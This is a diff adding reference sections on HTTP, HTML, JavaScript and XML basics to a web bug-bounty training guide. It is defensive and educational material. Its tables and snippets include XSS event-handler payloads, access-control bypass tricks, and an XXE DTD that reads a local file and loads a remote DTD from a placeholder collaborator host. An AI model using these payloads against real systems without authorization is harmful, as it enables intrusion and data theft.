@@ -309,6 +309,209 @@ If a request has 20 headers, don't try to read all 20 at once. Put on your "secu
 
 ---
 
+## 1.8 HTTP Fundamentals Quick Reference: Methods, Headers, Status Codes, Parameters & Cookies
+
+Before you hunt complex vulnerabilities, you need effortless fluency with the five building blocks inside every Burp request and response. Keep this quick-reference handbook section bookmarked whenever a response surprises you.
+
+### HTTP Methods (Verbs)
+An HTTP method tells the server *what action* you want to perform on a resource. Developers often assume browsers only send `GET` and `POST`, so alternative methods slip past access controls or CSRF checks.
+
+| Method | Normal Purpose | What to Check as a Tester |
+| :--- | :--- | :--- |
+| **`GET`** | Fetch data (should be read-only) | Sensitive data/tokens leaked in URL, logs, or `Referer`; state changes over `GET` (CSRF!) |
+| **`POST`** | Create data or submit a form/action | Missing CSRF protection, mass assignment in body, duplicate submission/race conditions |
+| **`PUT`** | Replace an entire resource | Can you upload arbitrary files or overwrite another user's object (IDOR)? |
+| **`PATCH`** | Partially update a resource | Adding unexpected fields (`"role":"admin"`, `"isVerified":true`) that the server accepts |
+| **`DELETE`** | Delete a resource | Missing authorization check when changing the ID, or unauthenticated deletion |
+| **`HEAD`** | Same as `GET`, headers only (no body) | Sometimes bypasses naive auth middleware written only for `if (req.method === 'GET')` |
+| **`OPTIONS`** | Ask what methods/CORS rules are allowed | Reveals `Allow:` methods and misconfigured `Access-Control-Allow-*` headers |
+| **`TRACE`** | Echoes the request back (debugging) | Rarely enabled today; can reveal headers added by upstream proxies |
+
+> **Method Override Trick:** Even when a server blocks `PUT` or `DELETE`, frameworks sometimes honor `?_method=DELETE` or headers like `X-HTTP-Method-Override: PUT` inside a normal `POST`.
+
+### Essential HTTP Headers (Request & Response)
+Headers are `Name: Value` pairs carrying metadata around the request or response body.
+
+| Header | Side | Why Bug Hunters Care |
+| :--- | :--- | :--- |
+| **`Host`** | Request | Identifies the target site; swapping it can test password-reset poisoning or virtual-host routing |
+| **`Authorization`** | Request | Usually carries `Bearer <JWT>` or `Basic <base64>` credentials |
+| **`Cookie`** | Request | Carries session IDs and app preferences back to the server |
+| **`Content-Type`** | Both | Tells the parser how to read the body (`application/json`, `application/xml`, `application/x-www-form-urlencoded`, `multipart/form-data`) |
+| **`Origin` / `Referer`** | Request | Shows which page sent the request (core to CSRF and CORS checks) |
+| **`User-Agent`** | Request | Browser/app identifier — occasionally logged unsafely (Blind XSS) or queried in SQL |
+| **`X-Forwarded-For` / `X-Real-IP`** | Request | Sometimes trusted blindly to bypass IP rate limits or admin allowlists |
+| **`Set-Cookie`** | Response | Creates or updates browser cookies and their security flags |
+| **`Location`** | Response | Redirect destination on `3xx` responses (check for Open Redirects and sensitive tokens in URLs) |
+| **`Content-Security-Policy`** | Response | Browser rulebook restricting where scripts, frames, and images may load from |
+| **`Access-Control-Allow-Origin`** | Response | Decides which external websites may read the response via JavaScript (CORS) |
+| **`X-Frame-Options`** | Response | Prevents other sites from embedding this page inside an `<iframe>` (Clickjacking) |
+| **`Strict-Transport-Security`** | Response | Forces HTTPS (HSTS) so browsers refuse plain HTTP downgrades |
+| **`Cache-Control`** | Response | Controls whether sensitive responses get cached by browsers or shared CDNs |
+| **`Server` / `X-Powered-By`** | Response | Reveals backend tech/versions (useful for fingerprinting, usually informational alone) |
+
+### HTTP Status Codes (What They Actually Tell You)
+Read status codes like a detective comparing *before* and *after* edits in Repeater — a change from `403` to `200` or from `404` to `500` tells you immediately that your input hit a different code path.
+
+| Range | Code | Plain-English Meaning | Testing Clue |
+| :--- | :--- | :--- | :--- |
+| **`2xx`** | `200 OK` | Request succeeded | Check body size too — some apps return `200 OK` with `"error":"denied"` inside JSON! |
+| **`2xx`** | `201 Created` / `204 No Content` | New item created / action succeeded with empty body | Confirm whether an unauthorized action actually changed state |
+| **`3xx`** | `301` / `302` / `307` | Redirect to `Location:` header | Inspect the `302` response body in Burp! Sometimes apps send sensitive HTML *alongside* a redirect |
+| **`3xx`** | `304 Not Modified` | Cached version is still valid | Remove `If-None-Match` / `If-Modified-Since` in Repeater to see the full response |
+| **`4xx`** | `400 Bad Request` | Malformed syntax or failed validation | Your payload broke parsing (common SQL/JSON/XML clue) |
+| **`4xx`** | `401 Unauthorized` | Server doesn't know *who* you are (missing/bad login) | Session expired, token invalid, or auth header missing |
+| **`4xx`** | `403 Forbidden` | Server knows who you are, but says *no* | Prime spot to test path/method/header access-control bypasses |
+| **`4xx`** | `404 Not Found` | Route or object doesn't exist — *or is hidden* | Comparing `404` vs `403` can reveal valid usernames, IDs, or private routes |
+| **`4xx`** | `405 Method Not Allowed` | Path exists, wrong HTTP verb | Switch `GET` ↔ `POST` ↔ `PUT` ↔ `PATCH` ↔ `DELETE`! |
+| **`4xx`** | `415 Unsupported Media Type` | Wrong `Content-Type` | Try JSON vs form-encoded vs XML |
+| **`4xx`** | `429 Too Many Requests` | Rate limit triggered | Check whether limits apply per-IP, per-user, or can be bypassed in authorized labs |
+| **`5xx`** | `500 Internal Server Error` | Unhandled backend crash | Huge clue for injection, deserialization, or missing error handling (watch for stack traces!) |
+| **`5xx`** | `502` / `503` / `504` | Proxy/gateway failed or timed out | A `504` right after a `sleep(5)` payload can confirm blind time-based behavior |
+
+### Input Parameters: Every Place User Input Hides
+Beginners only test `?id=1` in the URL. Real vulnerabilities live in *every* part of an HTTP request that the server parses:
+1. **Query string parameters:** `/search?q=coffee&page=2&sort=asc`
+2. **Form body parameters (`application/x-www-form-urlencoded`):** `email=a@b.com&role=user`
+3. **JSON / GraphQL bodies (`application/json`):** `{"user":{"id":42},"filter":"active"}` — watch nested objects, arrays, and booleans!
+4. **XML / SOAP bodies (`application/xml`):** `<user><id>42</id></user>` — prime XXE surface
+5. **Multipart file uploads (`multipart/form-data`):** Both the *file contents* **and** metadata (`filename="avatar.png"`, `Content-Type: image/png`)
+6. **URL path segments:** `/api/v1/users/42/invoices/99` — REST apps hide IDs directly in the path
+7. **URL fragments (`#section`):** Never sent to the server, *only* read by client-side JavaScript (huge DOM XSS source!)
+8. **HTTP headers & Cookies:** `User-Agent`, `Referer`, `Accept-Language`, `X-Forwarded-For`, and `Cookie: theme=dark`
+
+### Cookies at a Glance (How Sessions Ride Every Request)
+Because HTTP is **stateless** (the server forgets you after every response), websites hand your browser a **cookie** via `Set-Cookie`. Your browser automatically attaches matching cookies on every subsequent request.
+
+```http
+Set-Cookie: session=k9X2pLm7Q4rTz8Vb; Path=/; Domain=.example.com; Max-Age=3600; Secure; HttpOnly; SameSite=Lax
+```
+
+| Attribute | What It Does | Security Impact If Missing or Weak |
+| :--- | :--- | :--- |
+| **`HttpOnly`** | Blocks JavaScript (`document.cookie`) from reading the cookie | XSS can steal the session cookie directly |
+| **`Secure`** | Only sends the cookie over HTTPS | Network eavesdroppers on plain HTTP can capture it |
+| **`SameSite`** | Controls cross-site sending (`Strict`, `Lax`, or `None`) | Missing or `None` opens the door to CSRF attacks |
+| **`Domain`** | Which hosts receive the cookie (`example.com` vs `.example.com`) | Overly broad `.example.com` shares cookies with every subdomain (even a forgotten vulnerable one!) |
+| **`Path`** | Restricts cookie to a URL prefix (e.g., `/admin`) | Not a strong security boundary by itself (browser same-origin JS can still bypass path scoping via iframes) |
+| **`Expires` / `Max-Age`** | How long the cookie lives | Excessively long lifetimes widen the window if a token leaks |
+
+*(For attacking weak/unsigned cookies, see **Module 4.11: Cookie Manipulation & Cookie Security Flaws**.)*
+
+---
+
+## 1.9 HTML Basics for Bug Hunting
+
+You do not need to be a frontend designer — you only need to read HTML the way a **browser parser** reads it, so you can spot *where your input lands* and *what tags can act*.
+
+### The Structure of an HTML Element
+```html
+<input type="text" name="username" value="USER_INPUT" class="field">
+<!--   ^           ^                      ^                        -->
+<!--   attribute   attr name              attr value               -->
+<!-- (tag: <input>) · this line is an HTML comment                 -->
+```
+- **Tags** (`<p>`, `<a>`, `<input>`, `<script>`, `<img>`, `<svg>`, `<iframe>`) define *what* the element is.
+- **Attributes** (`href`, `src`, `value`, `onclick`, `onerror`, `onload`) give the tag properties or **event handlers** that execute JavaScript.
+- **Comments** (`<!-- ... -->`) are invisible on screen, *not* invisible in Burp! Developers accidentally leave admin paths, TODO notes, test accounts, or disabled debug forms inside HTML comments.
+- **HTML Entities** (`&lt;` = `<`, `&gt;` = `>`, `&quot;` = `"`, `&#39;` = `'`, `&amp;` = `&`) tell the browser *"render this as harmless text, do NOT treat it as HTML markup."* If your `<` comes back as `&lt;` in the raw HTTP response, HTML injection is usually blocked in that exact spot.
+
+### Security-Sensitive HTML Tags Every Tester Knows
+
+| Tag / Feature | Why It Matters for Bug Hunting |
+| :--- | :--- |
+| **`<form action="..." method="POST">`** | Shows where data goes and reveals **hidden inputs** (`<input type="hidden" name="price" value="10">`, `csrf`, `role`, `redirectUrl`) |
+| **`<script>`** | Runs JavaScript directly (or loads external `.js` bundles worth reading in Module 3!) |
+| **`<img src=x onerror=...>` / `<svg onload=...>`** | Executes JavaScript via event handlers even when `<script>` tags are blocked |
+| **`<a href="...">`** | Accepts `javascript:` URLs if the scheme is not allowlisted (XSS) or arbitrary hosts (phishing/open redirect) |
+| **`<iframe>`** | Embeds another page — central to Clickjacking, SSRF in PDF generators, and `postMessage` bugs |
+| **`<base href="...">`** | Changes the base URL for all relative links/scripts on the page (classic CSP nonce bypass!) |
+| **`<meta http-equiv="refresh" content="0;url=...">`** | Can redirect victims even without JavaScript (HTML Injection!) |
+
+### The Golden Rule: Raw HTTP Response ≠ DevTools "Elements" Tab
+When you inspect a page in DevTools **Elements**, you are looking at the *already parsed and JS-modified* DOM tree. Always check **Burp Repeater's raw Response** first so you see the exact quotes, backslashes, and tags the server actually sent.
+
+---
+
+## 1.10 JavaScript Basics for Bug Hunting
+
+Modern web apps push huge chunks of logic into JavaScript files. Reading just enough JS to follow *where data comes from* and *where it goes* unlocks hidden endpoints, DOM XSS, logic flaws, and client-side auth bypasses.
+
+### 1. Spotting Variables, Functions & Conditionals
+You don't need to memorize every framework. Look for the **decision points**:
+```javascript
+const user = JSON.parse(localStorage.getItem('user')); // Source: client-controlled!
+if (user.role === 'admin') {
+  fetch('/api/internal/export?userId=' + user.id);     // Hidden endpoint!
+}
+```
+Notice two instant discoveries in four lines:
+1. A hidden API route (`/api/internal/export`) you might never see as a normal user.
+2. Client-side UI gating (`if (user.role === 'admin')`) — always replay that API call from a **normal user** session in Burp to check if the *backend* actually enforces it!
+
+### 2. Sources & Sinks (The Mental Model for DOM Bugs)
+- **Sources** = where attacker-controlled data *enters* JS:
+  - `location.search`, `location.hash`, `location.href`, `document.referrer`, `window.name`, `localStorage`, `sessionStorage`, `event.data` (from `postMessage`), and API JSON responses.
+- **Sinks** = dangerous functions that *execute or render* that data:
+  - HTML/DOM sinks: `innerHTML`, `outerHTML`, `document.write()`, `insertAdjacentHTML()`, React `dangerouslySetInnerHTML`, jQuery `.html()`
+  - JS execution sinks: `eval()`, `Function()`, `setTimeout("string")`, `setInterval("string")`
+  - Navigation sinks: `location.href = userUrl`, `window.open(userUrl)` (watch for `javascript:` or open redirects!)
+- **Safe alternative to recognize:** `element.textContent = userInput` treats input as plain text and is *not* vulnerable to HTML/JS injection.
+
+### 3. Reading `fetch()`, `localStorage` & `postMessage`
+- **`fetch('/api/...', { method: 'POST', headers: {...}, body: JSON.stringify(...) })`** reveals exact API paths, HTTP methods, custom headers, and expected JSON keys.
+- **`localStorage` / `sessionStorage`** often store JWTs or feature flags. Unlike `HttpOnly` cookies, *any* XSS can read them immediately.
+- **`window.addEventListener('message', (e) => { ... })`** accepts cross-window messages — always check if `e.origin` is compared with strict equality (`===`).
+- **Regex pitfalls:** A JS check like `/target\.com/.test(url)` matches `https://target.com.evil.test`! Missing `^` (start) and `$` (end) anchors break allowlists constantly.
+- **Prototype chain basics:** Every JS object inherits from `Object.prototype`. If unsafe recursive merge code copies keys like `__proto__` or `constructor.prototype`, attackers can pollute shared properties across the page (Prototype Pollution).
+
+### 4. Surviving Minified JavaScript
+Production JS looks like one giant unreadable line (`function a(b,c){return b+c}`). Don't panic:
+- In **DevTools → Sources**, click the **`{ }` Pretty-Print** button at the bottom left.
+- In **Burp**, search across all loaded scripts using **Proxy → HTTP history → Filter** (make sure `.js` is shown!) and search for high-value keywords: `/api/`, `admin`, `role`, `token`, `innerHTML`, `postMessage`, `redirect`, `eval(`.
+- Check if `.js.map` **source maps** exist alongside the bundle — if exposed, they reconstruct the clean original source code!
+
+---
+
+## 1.11 XML Basics for Bug Hunting
+
+JSON dominates modern REST APIs, yet XML still powers enterprise login systems (**SAML**), legacy SOAP APIs, RSS/Atom feeds, **SVG images**, and Office files (**DOCX, XLSX, PPTX** are literally ZIP archives full of XML!).
+
+### Anatomy of an XML Document
+```xml
+<?xml version="1.0" encoding="UTF-8"?>
+<user id="42">
+  <name>Alice &amp; Bob</name>
+  <bio><![CDATA[Raw text with <special> chars]]></bio>
+</user>
+```
+- **Prolog (`<?xml ...?>`):** Optional declaration of version and encoding.
+- **Elements & Attributes:** Case-sensitive tags (`<User>` ≠ `<user>`) that *must* be properly closed and nested.
+- **Special characters:** Just like HTML, `<`, `>`, `&`, `"`, and `'` are escaped as entities (`&lt;`, `&gt;`, `&amp;`, `&quot;`, `&apos;`).
+- **CDATA (`<![CDATA[ ... ]]>`):** Tells the parser *"treat everything inside as literal text."*
+- **Namespaces (`xmlns:soap="..."`):** Prefixes like `<soap:Body>` avoid tag name collisions.
+
+### DTD & Entities (Where XXE Is Born)
+A **DTD (Document Type Definition)** sits inside `<!DOCTYPE ...>` at the top of an XML document and can define **entities** — essentially find-and-replace variables:
+
+```xml
+<!DOCTYPE note [
+  <!ENTITY greeting "Hello World">
+  <!ENTITY secret SYSTEM "file:///etc/hostname">
+  <!ENTITY % remote SYSTEM "http://YOUR-COLLAB/evil.dtd">
+]>
+<note>&greeting;</note>
+```
+
+There are three entity types to recognize immediately:
+1. **Internal Entity:** `<!ENTITY greeting "Hello">` — holds literal text defined inline. (Even harmless internal entities can confirm whether the parser evaluates DTDs, or be abused in nested entity expansion DoS — *do not run DoS payloads against live targets!*)
+2. **External Entity (`SYSTEM` / `PUBLIC`):** Tells the XML parser to **fetch a local file (`file://`) or make a network request (`http://`)** and substitute the result right where `&secret;` appears. That is **XXE (XML External Entity) Injection** — covered in full in **Module 5.5**.
+3. **Parameter Entity (`%`):** Works *only inside the DTD* itself — used in **Blind XXE** to load an external DTD from Burp Collaborator when the server doesn't echo `&entity;` back in the response.
+
+> **Hidden XML Surfaces:** Even if a site looks 100% JSON, test uploading an **SVG** image, importing a **DOCX/XLSX** spreadsheet, or switching a request's `Content-Type: application/json` to `Content-Type: application/xml` — many enterprise frameworks parse XML automatically if you ask!
+
+---
+
 ## Go Do This Before Moving On
 
 Stop reading for 30 minutes and actually build your muscle memory right now:
